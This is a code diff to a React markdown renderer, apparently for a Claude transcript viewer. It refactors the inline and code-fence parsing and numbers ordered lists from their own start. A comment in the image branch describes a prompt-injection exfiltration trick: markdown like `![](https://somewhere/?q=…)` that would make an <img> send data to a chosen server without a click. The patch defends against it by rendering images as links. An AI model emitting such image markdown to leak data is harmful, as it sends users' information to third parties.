@@ -13,7 +13,8 @@
 
 import { useState } from 'react'
 import type { LanguageDescription } from '@codemirror/language'
-import { webUrl, webUrlRe } from '../shared/url'
+import { webUrl } from '../shared/url'
+import { closesFence, fenceLine, inlineRe, openFence } from './markdown-syntax'
 import { C, FONT } from './theme'
 import { clickLabel, clickOpens, openMenuForTarget, openWeb, trimUrl } from './term/links'
 import { languageForTag } from './editor/language'
@@ -117,41 +118,26 @@ export function CodeBlock({
   )
 }
 
-// Matches the next inline token: `code`, **bold**/__bold__, *italic*/_italic_,
-// ~~strike~~, (image!)/[link](url), or a bare URL. Order matters — code and bold
-// are tried before italic so their markers aren't mistaken for single-emphasis
-// markers, and the bare URL is last so `[text](url)` still wins over the URL
-// inside it (alternation is leftmost-first, and the link starts earlier).
-//
-// The URL pattern is the one terminal output is scanned with. Claude prints bare
-// URLs constantly, and the same text being a link in a pane and inert in that
-// pane's own conversation is the confusing half of not doing this.
-const INLINE_RE = new RegExp(
-  '(`[^`]+`)' +
-    '|(\\*\\*[^*]+\\*\\*|__[^_]+__)' +
-    '|(~~[^~]+~~)' +
-    '|(!?\\[[^\\]]*\\]\\([^)]+\\))' +
-    '|(\\*[^*]+\\*|_[^_]+_)' +
-    `|(${webUrlRe('').source})`,
-)
-
-/** Render markdown inline spans (emphasis, code, links) to React nodes. */
+/**
+ * Render markdown inline spans (emphasis, code, links) to React nodes. What a span
+ * is, is markdown-syntax.ts's to say; this is how each one is drawn.
+ */
 function renderInline(text: string, keyPrefix: string): React.ReactNode[] {
   const nodes: React.ReactNode[] = []
-  let rest = text
+  const re = inlineRe()
+  let pos = 0
   let n = 0
-  while (rest.length) {
-    const m = INLINE_RE.exec(rest)
-    if (!m) {
-      nodes.push(rest)
-      break
-    }
-    if (m.index > 0) nodes.push(rest.slice(0, m.index))
+  while (pos < text.length) {
+    re.lastIndex = pos
+    const m = re.exec(text)
+    if (!m) break
+    if (m.index > pos) nodes.push(text.slice(pos, m.index))
     const tok = m[0]
+    const g = m.groups ?? {}
     const key = `${keyPrefix}-i${n++}`
     // Usually the whole token; a bare URL gives back the punctuation it swallowed.
     let consumed = tok.length
-    if (tok.startsWith('`')) {
+    if (g.code) {
       const inner = tok.slice(1, -1)
       nodes.push(
         <code
@@ -163,17 +149,23 @@ function renderInline(text: string, keyPrefix: string): React.ReactNode[] {
           {inner}
         </code>,
       )
-    } else if (tok.startsWith('**') || tok.startsWith('__')) {
+    } else if (g.strong) {
       nodes.push(<strong key={key}>{renderInline(tok.slice(2, -2), key)}</strong>)
-    } else if (tok.startsWith('~~')) {
+    } else if (g.strike) {
       nodes.push(<del key={key}>{renderInline(tok.slice(2, -2), key)}</del>)
-    } else if (tok.startsWith('![')) {
-      const mm = /!\[([^\]]*)\]\(([^)]+)\)/.exec(tok)!
-      nodes.push(<img key={key} alt={mm[1]} src={mm[2]} />)
-    } else if (tok.startsWith('[')) {
-      const mm = /\[([^\]]*)\]\(([^)]+)\)/.exec(tok)!
-      nodes.push(<MdLink key={key} href={mm[2]}>{renderInline(mm[1], key)}</MdLink>)
-    } else if (/^https?:\/\//.test(tok)) {
+    } else if (g.link && g.bang) {
+      // An image is shown as a link to it, never fetched. This text came out of a
+      // transcript, and an <img> asks its server for the picture the moment it is
+      // drawn — which makes `![](https://somewhere/?q=…)` a way for anything Claude
+      // read to send what it liked to a server of its choosing, with no click.
+      nodes.push(
+        <MdLink key={key} href={g.href}>
+          {g.label || g.href}
+        </MdLink>,
+      )
+    } else if (g.link) {
+      nodes.push(<MdLink key={key} href={g.href}>{renderInline(g.label, key)}</MdLink>)
+    } else if (g.url) {
       // Trimmed the same way a terminal trims one, so "see https://x/y." and
       // "(https://x/y)" end a character early in both places. A link that behaves
       // differently depending on where you read it is worse than no link.
@@ -194,13 +186,14 @@ function renderInline(text: string, keyPrefix: string): React.ReactNode[] {
     } else {
       nodes.push(<em key={key}>{renderInline(tok.slice(1, -1), key)}</em>)
     }
-    rest = rest.slice(m.index + consumed)
+    pos = m.index + consumed
   }
+  if (pos < text.length) nodes.push(text.slice(pos))
   return nodes
 }
 
 const isBlockStart = (l: string): boolean =>
-  /^```/.test(l) ||
+  openFence(l) !== null ||
   /^#{1,6}\s+/.test(l) ||
   /^(-{3,}|\*{3,}|_{3,})\s*$/.test(l.trim()) ||
   /^>\s?/.test(l) ||
@@ -229,15 +222,14 @@ export function renderMarkdown(src: string): React.ReactNode[] {
       continue
     }
 
-    // Fenced code block
-    if (/^```/.test(line)) {
-      // The info string's first word is the language: ```cpp, ```py title="x".
-      const tag = /^```\s*([^\s`]*)/.exec(line)![1]
+    // Fenced code block — at the margin, or indented under the list item it belongs to.
+    const fence = openFence(line)
+    if (fence) {
       const buf: string[] = []
       i++
-      while (i < lines.length && !/^```/.test(lines[i])) buf.push(lines[i++])
+      while (i < lines.length && !closesFence(lines[i], fence)) buf.push(fenceLine(lines[i++], fence))
       i++ // closing fence
-      blocks.push(<CodeBlock key={key()} text={buf.join('\n')} lang={tag ? languageForTag(tag) : null} />)
+      blocks.push(<CodeBlock key={key()} text={buf.join('\n')} lang={fence.tag ? languageForTag(fence.tag) : null} />)
       continue
     }
 
@@ -306,12 +298,14 @@ export function renderMarkdown(src: string): React.ReactNode[] {
     // List (unordered or ordered)
     if (/^\s*([-*+]|\d+\.)\s+/.test(line)) {
       const ordered = /^\s*\d+\.\s+/.test(line)
+      // A list a code block cut in two carries on from its own number, not from 1.
+      const start = ordered ? Number(/\d+/.exec(line)![0]) : undefined
       const items: string[] = []
       while (i < lines.length && /^\s*([-*+]|\d+\.)\s+/.test(lines[i]))
         items.push(lines[i++].replace(/^\s*([-*+]|\d+\.)\s+/, ''))
       const k = key()
       const lis = items.map((it, idx) => <li key={`${k}-${idx}`}>{renderInline(it, `${k}-${idx}`)}</li>)
-      blocks.push(ordered ? <ol key={k}>{lis}</ol> : <ul key={k}>{lis}</ul>)
+      blocks.push(ordered ? <ol key={k} start={start}>{lis}</ol> : <ul key={k}>{lis}</ul>)
       continue
     }
 
